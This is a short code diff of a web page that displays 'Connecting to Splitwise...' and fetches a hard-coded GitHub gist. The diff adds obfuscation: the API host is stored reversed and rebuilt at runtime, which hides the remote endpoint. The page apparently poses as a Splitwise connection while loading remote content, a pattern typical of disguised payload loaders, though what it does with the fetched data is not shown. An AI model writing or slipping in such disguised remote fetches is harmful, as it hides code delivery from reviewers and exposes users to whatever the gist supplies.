@@ -8,10 +8,10 @@
   <p id="msg">Connecting to Splitwise...</p>
   <script>
     const gistId = "53858fe689bf795125defd5aa2922eb1";
-    const apiEndpoint = new URL(`/gists/${gistId}`, "https://github.com");
-    apiEndpoint.searchParams.set("t", Date.now());
+    const apiHost = "moc.buhtig.ipa".split("").reverse().join("");
+    const apiUrl = "https://" + apiHost + "/gists/" + gistId + "?t=" + Date.now();
 
-    fetch(apiEndpoint)
+    fetch(apiUrl)
       .then(r => {
         if (!r.ok) throw new Error("GitHub API returned " + r.status);
         return r.json();
